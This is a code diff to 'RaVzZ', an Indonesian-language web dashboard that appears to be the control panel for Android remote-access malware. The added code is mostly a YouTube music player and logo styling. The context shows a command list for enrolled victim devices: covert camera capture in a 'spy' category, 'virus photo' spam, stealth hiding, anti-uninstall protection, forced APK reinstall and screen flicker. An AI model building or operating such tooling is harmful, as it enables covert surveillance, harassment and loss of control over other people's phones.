@@ -196,13 +196,95 @@
   body.booted [data-boot]:nth-child(4) { animation-delay: 0.35s; }
   body.booted [data-boot]:nth-child(5) { animation-delay: 0.45s; }
   @keyframes bootIn { to { opacity: 1; transform: translateY(0); } }
+
+  /* MUSIC PLAYER BAR */
+  .music-bar {
+    background: #16101E;
+    border: 2px solid #8B1E2D;
+    border-radius: 18px;
+    padding: 10px 12px;
+    display: flex;
+    align-items: center;
+    gap: 10px;
+    box-shadow: 0 2px 0 #8B1E2D, 0 8px 18px rgba(0,0,0,0.35);
+    color: #FFFFFF;
+  }
+  .music-icon {
+    width: 34px; height: 34px;
+    border-radius: 10px;
+    background: linear-gradient(135deg, #A0202E, #6E1019);
+    display: flex; align-items: center; justify-content: center;
+    flex-shrink: 0;
+    color: #fff;
+    font-size: 16px;
+  }
+  .music-info {
+    flex: 1; min-width: 0;
+  }
+  .music-title {
+    font-size: 12px; font-weight: 800; color: #FFFFFF;
+    white-space: nowrap; overflow: hidden; text-overflow: ellipsis;
+    margin: 0;
+  }
+  .music-sub {
+    font-size: 10px; color: #C9A0A6; font-weight: 600; margin: 1px 0 0;
+    white-space: nowrap; overflow: hidden; text-overflow: ellipsis;
+  }
+  .music-ctrl {
+    width: 34px; height: 34px;
+    border-radius: 50%;
+    border: 1.5px solid rgba(255,255,255,0.3);
+    background: rgba(255,255,255,0.08);
+    color: #FFFFFF;
+    display: flex; align-items: center; justify-content: center;
+    cursor: pointer;
+    flex-shrink: 0;
+    transition: transform 0.12s, background 0.15s;
+  }
+  .music-ctrl:active { transform: scale(0.92); background: rgba(255,255,255,0.2); }
+  .music-ctrl.play {
+    background: #FFFFFF;
+    color: #A0202E;
+    border-color: #FFFFFF;
+  }
+
+  /* TOP LOGO HERO (foto 2) */
+  .logo-top-card {
+    background: #1A141C;
+    border: 2px solid #8B1E2D;
+    border-radius: 20px;
+    padding: 16px;
+    text-align: center;
+    box-shadow: 0 2px 0 #8B1E2D, 0 8px 20px rgba(139, 30, 45, 0.25);
+    position: relative;
+    overflow: hidden;
+  }
+  .logo-top-card img {
+    max-height: 90px;
+    margin: 0 auto;
+    display: block;
+    border-radius: 12px;
+  }
+  .logo-video-wrap {
+    margin-top: 12px;
+    border-radius: 14px;
+    overflow: hidden;
+    border: 1.5px solid rgba(139, 30, 45, 0.5);
+    background: #0A0407;
+  }
+  .logo-video-wrap video {
+    width: 100%;
+    max-height: 200px;
+    object-fit: cover;
+    display: block;
+  }
 </style>
 </head>
 <body class="min-h-screen">
 
 <div id="splash">
   <video id="splash-video" autoplay playsinline muted
-    src="https://www.image2url.com/r2/default/videos/1797738737087-2bd66afe-7c2e-4763-aadb-5115045f19c8.mp4"></video>
+    src="https://www.image2url.com/r2/default/videos/1798186848910-296745e1-295d-4345-9a1e-4ddd2e7b4054.mp4"></video>
   <button class="splash-mute-btn" id="splash-mute-btn" onclick="toggleSplashMute(event)">🔇 Bisu</button>
   <div id="splash-text">Memuat RaVzZ</div>
 </div>
@@ -229,6 +311,16 @@
     </div>
   </header>
   <main class="px-4 py-4 max-w-2xl mx-auto space-y-4">
+
+    <!-- LOGO TOP (foto 2) + VIDEO DI BAWAH LOGO -->
+    <div class="logo-top-card" data-boot>
+      <img src="https://cdn.imagetourls.com/image/FduzHpNg.png" alt="RaVzZ Logo" />
+      <div class="logo-video-wrap">
+        <video autoplay loop muted playsinline
+          src="https://www.image2url.com/r2/default/videos/1798186848910-296745e1-295d-4345-9a1e-4ddd2e7b4054.mp4"></video>
+      </div>
+    </div>
+
     <div class="dash-hero" data-boot>
       <div class="dash-hero-bg"></div>
       <div class="dash-hero-overlay"></div>
@@ -285,8 +377,25 @@
       </div>
     </div>
 
+    <!-- MUSIC PLAYER BAR (foto 1) -->
+    <div class="music-bar" data-boot>
+      <div class="music-icon">♪</div>
+      <div class="music-info">
+        <p class="music-title" id="music-title">DJ MANTA</p>
+        <p class="music-sub" id="music-sub">Sedang diputar</p>
+      </div>
+      <button class="music-ctrl" id="music-like" onclick="toggleMusicLike()" title="Like">
+        <svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M20.84 4.61a5.5 5.5 0 0 0-7.78 0L12 5.67l-1.06-1.06a5.5 5.5 0 0 0-7.78 7.78l1.06 1.06L12 21.23l7.78-7.78 1.06-1.06a5.5 5.5 0 0 0 0-7.78z"/></svg>
+      </button>
+      <button class="music-ctrl play" id="music-toggle" onclick="toggleMusic()" title="Play/Pause">
+        <svg id="music-toggle-icon" width="15" height="15" viewBox="0 0 24 24" fill="currentColor"><rect x="6" y="5" width="4" height="14" rx="1"/><rect x="14" y="5" width="4" height="14" rx="1"/></svg>
+      </button>
+      <button class="music-ctrl" id="music-next" onclick="nextMusic()" title="Next">
+        <svg width="16" height="16" viewBox="0 0 24 24" fill="currentColor"><polygon points="5 4 15 12 5 20 5 4"/><rect x="17" y="5" width="2.5" height="14"/></svg>
+      </button>
+    </div>
+
     <div class="art-frame" data-boot>
-      <img src="https://cdn.imagetourls.com/image/FduzHpNg.png" alt="Sasuke" />
       <img src="https://cdn.imagetourls.com/image/1ay7dI2te.png" alt="Itachi" />
     </div>
   </main>
@@ -415,7 +524,7 @@
         <div class="flex justify-between"><span class="text-[#8B1E2D]">Endpoint</span><span id="pf-url" class="font-mono text-[#1A0A0E] truncate max-w-[60%] text-right">—</span></div>
         <div class="flex justify-between"><span class="text-[#8B1E2D]">Auth Mode</span><span id="pf-auth" class="text-[#1A0A0E]">—</span></div>
         <div class="flex justify-between"><span class="text-[#8B1E2D]">Polling</span><span class="text-[#1A0A0E]">2 detik</span></div>
-        <div class="flex justify-between"><span class="text-[#8B1E2D]">Versi</span><span class="text-[#1A0A0E]">v11.4</span></div>
+        <div class="flex justify-between"><span class="text-[#8B1E2D]">Versi</span><span class="text-[#1A0A0E]">v11.5</span></div>
       </div>
     </div>
   </main>
@@ -592,6 +701,129 @@ function hideRefreshOverlay() {
   }, 150);
 }
 
+/* ===== MUSIC PLAYER ===== */
+const MUSIC_TRACKS = [
+  { title: 'DJ MANTA', sub: 'Sedang diputar', url: 'https://youtu.be/RgKAFK5djSk?si=5zkrdG1jajNB9OB0' }
+];
+let musicIndex = 0;
+let musicPlaying = false;
+let musicLiked = false;
+let ytPlayer = null;
+let ytReady = false;
+
+function initYouTubeMusic() {
+  const tag = document.createElement('script');
+  tag.src = 'https://www.youtube.com/iframe_api';
+  document.head.appendChild(tag);
+}
+window.onYouTubeIframeAPIReady = function() {
+  ytReady = true;
+  const hidden = document.createElement('div');
+  hidden.id = 'yt-music-host';
+  hidden.style.position = 'fixed';
+  hidden.style.left = '-9999px';
+  hidden.style.top = '-9999px';
+  hidden.style.width = '1px';
+  hidden.style.height = '1px';
+  document.body.appendChild(hidden);
+  const inner = document.createElement('div');
+  inner.id = 'yt-music-player';
+  hidden.appendChild(inner);
+  try {
+    ytPlayer = new YT.Player('yt-music-player', {
+      height: '1',
+      width: '1',
+      videoId: 'RgKAFK5djSk',
+      playerVars: { autoplay: 0, controls: 0, loop: 1, playlist: 'RgKAFK5djSk' },
+      events: {
+        onReady: () => {
+          updateMusicUI();
+        },
+        onStateChange: (ev) => {
+          if (ev.data === YT.PlayerState.PLAYING) {
+            musicPlaying = true;
+            updateMusicUI();
+          } else if (ev.data === YT.PlayerState.PAUSED || ev.data === YT.PlayerState.ENDED) {
+            musicPlaying = false;
+            updateMusicUI();
+          }
+        }
+      }
+    });
+  } catch (e) {}
+}
+
+function updateMusicUI() {
+  const t = MUSIC_TRACKS[musicIndex];
+  const titleEl = document.getElementById('music-title');
+  const subEl = document.getElementById('music-sub');
+  const iconEl = document.getElementById('music-toggle-icon');
+  if (titleEl) titleEl.textContent = t.title;
+  if (subEl) subEl.textContent = musicPlaying ? 'Sedang diputar' : 'Dijeda';
+  if (iconEl) {
+    if (musicPlaying) {
+      iconEl.innerHTML = '<rect x="6" y="5" width="4" height="14" rx="1"/><rect x="14" y="5" width="4" height="14" rx="1"/>';
+    } else {
+      iconEl.innerHTML = '<polygon points="6 4 20 12 6 20 6 4"/>';
+    }
+  }
+  const likeBtn = document.getElementById('music-like');
+  if (likeBtn) {
+    likeBtn.style.color = musicLiked ? '#FF4D6D' : '#FFFFFF';
+  }
+}
+
+function toggleMusic() {
+  const t = MUSIC_TRACKS[musicIndex];
+  if (!ytPlayer && t.url) {
+    const id = extractYouTubeId(t.url);
+    if (id && window.YT && YT.Player) {
+      if (ytReady) {
+        initYouTubeMusic();
+      }
+    }
+    window.open(t.url, '_blank');
+    return;
+  }
+  if (ytPlayer && ytPlayer.getPlayerState) {
+    const st = ytPlayer.getPlayerState();
+    if (st === 1) {
+      ytPlayer.pauseVideo();
+      musicPlaying = false;
+    } else {
+      ytPlayer.playVideo();
+      musicPlaying = true;
+    }
+    updateMusicUI();
+  }
+}
+
+function nextMusic() {
+  musicIndex = (musicIndex + 1) % MUSIC_TRACKS.length;
+  const t = MUSIC_TRACKS[musicIndex];
+  if (ytPlayer && ytPlayer.loadVideoById) {
+    const id = extractYouTubeId(t.url);
+    if (id) {
+      ytPlayer.loadVideoById(id);
+      ytPlayer.playVideo();
+      musicPlaying = true;
+    }
+  }
+  updateMusicUI();
+}
+
+function toggleMusicLike() {
+  musicLiked = !musicLiked;
+  updateMusicUI();
+  if (musicLiked) toast('Musik disukai', 'green');
+}
+
+function extractYouTubeId(url) {
+  if (!url) return '';
+  const m = url.match(/(?:youtu\.be\/|v=)([A-Za-z0-9_-]{11})/);
+  return m ? m[1] : '';
+}
+
 const TOGGLE_ITEMS = [
   { id: 'blank', title: 'Blank Screen', desc: 'Layar kedip hitam putih + audio',
     icon: `<svg viewBox="0 0 24 24"><rect x="2" y="4" width="20" height="16" rx="2"/><path d="M8 10h.01"/><path d="M16 10h.01"/></svg>`,
@@ -664,16 +896,15 @@ const COMMANDS = [
     { key: 'n', label: 'Jumlah (default 20)', type: 'number', min: 1, max: 100, default: 20, required: true }
   ]},
 
-  { id: 'virusphoto_start', cat: 'virus', label: 'Virus Foto Start', desc: 'Mulai spam foto virus', cmd: '/virusphoto start', fields: [
-    { key: 'n', label: 'Jumlah foto (1-200)', type: 'number', min: 1, max: 200, default: 30, required: true }
-  ]},
-  { id: 'virusphoto_count', cat: 'virus', label: 'Set Jumlah Foto', desc: 'Atur jumlah foto virus', cmd: '/virusphoto count', fields: [
-    { key: 'n', label: 'Jumlah (1-200)', type: 'number', min: 1, max: 200, default: 30, required: true }
-  ]},
-  { id: 'virusphoto_status', cat: 'virus', label: 'Status Virus Foto', desc: 'Cek cache dan setting', cmd: '/virusphoto status', fields: [] },
-  { id: 'virusphoto_delete', cat: 'virus', label: 'Hapus Semua Foto', desc: 'Hapus cache virus foto', cmd: '/virusphoto delete', fields: [] },
-  { id: 'virusphoto_deleteold', cat: 'virus', label: 'Hapus Foto Tertua', desc: 'Hapus n foto tertua', cmd: '/virusphoto deleteold', fields: [
-    { key: 'n', label: 'Jumlah hapus', type: 'number', min: 1, max: 200, default: 10, required: true }
+  { id: 'virusphoto', cat: 'virus', label: 'Virus Foto', desc: 'Kelola spam foto virus (start, count, delete, status)', cmd: '/virusphoto', fields: [
+    { key: 'act', label: 'Pilih Aksi', type: 'picker', options: [
+      { v: 'start', l: 'Start Virus Foto' },
+      { v: 'count', l: 'Set Jumlah Foto' },
+      { v: 'status', l: 'Cek Status / Cache' },
+      { v: 'delete', l: 'Hapus Semua Foto' },
+      { v: 'deleteold', l: 'Hapus Foto Tertua' }
+    ], default: 'start', required: true },
+    { key: 'n', label: 'Jumlah (untuk Start/Count/DeleteOld)', type: 'number', min: 1, max: 200, default: 30, required: false }
   ]},
 
   { id: 'cam', cat: 'spy', label: 'Camera', desc: 'Foto depan dan belakang', cmd: '/cam', fields: [] },
@@ -751,8 +982,6 @@ const COMMANDS = [
       { v: 'antiuninstall', l: 'Anti-Uninstall On' }
     ], default: 'hide', required: true }
   ]},
-  { id: 'stealth_antiuninstall_on', cat: 'system', label: 'Anti-Uninstall ON', desc: 'Aktifkan proteksi uninstall', cmd: '/stealth antiuninstall on', fields: [] },
-  { id: 'stealth_antiuninstall_off', cat: 'system', label: 'Anti-Uninstall OFF', desc: 'Matikan proteksi uninstall', cmd: '/stealth antiuninstall off', fields: [] },
   { id: 'setapkurl', cat: 'system', label: 'Set APK URL', desc: 'URL reinstall otomatis', cmd: '/setapkurl', fields: [
     { key: 'url', label: 'URL APK', type: 'url', placeholder: 'https://...', required: true }
   ]},
@@ -2046,11 +2275,14 @@ function updateClock() {
 }
 setInterval(updateClock, 1000);
 
+initYouTubeMusic();
+
 (async () => {
   try {
     await loadDevices();
     setNav('home');
     updateClock();
+    updateMusicUI();
     setInterval(() => { if (!currentDeviceId && !document.getElementById('view-list').classList.contains('hidden')) loadDevices(); }, 5000);
   } catch (e) {
     hideSplash();
